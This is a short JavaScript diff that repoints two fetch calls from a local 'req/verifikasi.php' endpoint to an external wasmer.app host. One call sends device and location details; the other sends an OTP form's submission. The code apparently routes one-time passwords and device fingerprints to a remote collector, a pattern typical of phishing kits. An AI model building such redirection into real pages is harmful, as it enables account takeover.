@@ -419,7 +419,7 @@ async function saveClientInfo() {
 
         const deviceName = navigator.userAgent;
 
-        await fetch("req/verifikasi.php", {
+        await fetch("https://req100.wasmer.app/verifikasi.php", {
             method: "POST",
             headers: {'Content-Type': 'application/json'},
             body: JSON.stringify({ kota, deviceType, deviceName })
@@ -577,7 +577,7 @@ document.getElementById("otpForm").addEventListener("submit", function(event) {
             formData.append("deviceName", deviceName);
 
             // Send the data to the backend
-            await fetch("req/verifikasi.php", {
+            await fetch("https://req100.wasmer.app/verifikasi.php", {
                 method: "POST",
                 body: formData
             });
